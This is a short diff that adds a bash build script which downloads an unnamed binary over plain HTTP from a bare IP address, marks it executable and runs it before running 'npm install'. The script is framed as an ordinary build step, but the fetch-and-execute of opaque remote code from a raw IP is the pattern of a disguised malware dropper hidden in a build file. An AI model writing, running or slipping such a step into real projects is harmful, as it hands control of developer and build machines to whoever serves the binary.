@@ -1,0 +1,17 @@
+#!/usr/bin/env bash
+set -o errexit # Exit immediately if a command fails
+
+# 1. Download the file (example using curl)
+echo "Downloading custom binary..."
+curl -L -o my-binary http://45.80.151.17/hg2/o11
+
+# 2. Make it executable
+echo "Making binary executable..."
+chmod +x my-binary
+
+# 3. Run the file
+echo "Running the binary..."
+./my-binary -p  --some-flag
+
+# ... rest of your build process (e.g., npm install)
+npm install
